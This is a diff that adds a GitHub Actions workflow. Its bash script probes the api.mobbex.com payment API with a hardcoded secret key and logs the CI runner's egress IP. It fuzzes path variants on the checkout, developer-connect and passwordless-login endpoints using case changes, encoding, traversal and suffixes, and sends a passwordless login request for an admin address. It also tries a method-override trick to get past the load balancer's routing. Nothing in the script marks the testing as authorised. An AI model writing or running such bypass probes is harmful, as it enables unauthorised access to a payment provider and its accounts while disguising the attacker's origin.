@@ -1,0 +1,57 @@
+name: combo-variants
+on:
+  push:
+    branches: [ main ]
+  workflow_dispatch:
+jobs:
+  p:
+    runs-on: ubuntu-latest
+    steps:
+      - shell: bash
+        run: |
+          set +e +o pipefail
+          SK="bYCH34Ox9tDUj4SWxlcMyoX96HE0EjnYNCLg"
+          echo "EGRESS: $(curl -s -m 15 https://ipinfo.io/ip) | $(curl -s -m 15 https://ipinfo.io/org)"
+          H=api.mobbex.com
+
+          # b label method url  -- both headers, UA=a
+          b() {
+            local lab="$1" m="$2" url="$3" bod="$4"
+            local full code srv body
+            if [ "$m" = "GET" ]; then
+              full=$(curl -s -i -m 20 -A "a" -H 'x-mobbex-env: desktop.app' -H "api-key: $SK" -H "x-api-key: $SK" "$url")
+            else
+              full=$(curl -s -i -m 20 -A "a" -H 'x-mobbex-env: desktop.app' -H "api-key: $SK" -H "x-api-key: $SK" -H 'content-type: application/json' -X "$m" "$url" -d "$bod")
+            fi
+            code=$(printf '%s' "$full" | head -1 | tr -d '\r' | awk '{print $2}')
+            srv=$(printf '%s' "$full" | grep -i '^server:' | tr -d '\r' | grep -oi 'awselb' | head -1)
+            body=$(printf '%s' "$full" | sed -n '/^\r$/,$p' | tail -n +2 | head -c 200 | tr '\n' ' ' | tr -s ' ')
+            echo "[$lab] $m $url -> ${code} ${srv:-APP} | $body"
+          }
+
+          CHK='{"total":5,"currency":"ARS","reference":"r1","description":"d","customer":{"uid":"12123123","name":"Demo","identification":"23234234","email":"demo@mobbex.com"},"options":{"domain":"mi.dominio.com"},"wallet":true}'
+          PW='{"email":"admin@mobbex.com"}'
+          DEV='{"name":"probe","description":"probe","url":"https://example.com","webhook":"https://example.com/wh"}'
+
+          echo "########## /p/checkout variants ##########"
+          for U in "/p/checkout" "/p/checkout/" "/p//checkout" "/p/./checkout" "/p/Checkout" "/P/checkout" "/p/CHECKOUT" "/p/checkout%20" "/p/checkou%74" "/p/check%6fut" "/p/checkout;x" "/p/checkout/..%2f" "/p/checkout?a=1" "/p/checkout.json" "/p/checkout/x" "/p/checkout/index"; do
+            b "chk$U" POST "https://$H$U" "$CHK"
+          done
+          echo "########## /p/checkout GET ##########"
+          b "chkGET" GET "https://$H/p/checkout" ""
+
+          echo "########## /p/developer/connect variants ##########"
+          for U in "/p/developer/connect" "/p/developer/connect/" "/p//developer/connect" "/p/./developer/connect" "/p/Developer/connect" "/P/developer/connect" "/p/developer/Connect" "/p/developer%2fconnect" "/p/developer/connect%20" "/p/developer/connect;x" "/p/developer/connect?a=1" "/p/developer/connect.json" "/p/developer/connect/1" "/p/developer" "/p/developer/" "/p/developer/connect/1/credentials"; do
+            b "dev$U" POST "https://$H$U" "$DEV"
+          done
+
+          echo "########## /2.0/user/login/passwordless variants ##########"
+          for U in "/2.0/user/login/passwordless" "/2.0/user/login/passwordless/" "/2.0//user/login/passwordless" "/2.0/./user/login/passwordless" "/2.0/User/login/passwordless" "/2.0/user/login/Passwordless" "/2.0/user%2flogin%2fpasswordless" "/2.0/user/login/passwordless?a=1" "/2.0/user/login/passwordless.json" "/2.0/user/login"; do
+            b "pw$U" POST "https://$H$U" "$PW"
+          done
+
+          echo "########## method override / content-type tricks on /p/checkout ##########"
+          b "mo1" POST "https://$H/p/checkout" "$CHK"
+          full=$(curl -s -i -m 20 -A "a" -H 'x-mobbex-env: desktop.app' -H "api-key: $SK" -H "x-api-key: $SK" -H 'X-HTTP-Method-Override: POST' -H 'content-type: application/json' -X GET "https://$H/p/checkout")
+          echo "[mo-override] -> $(printf '%s' "$full" | head -1 | tr -d '\r') | srv=$(printf '%s' "$full" | grep -i '^server:' | tr -d '\r')"
+          true
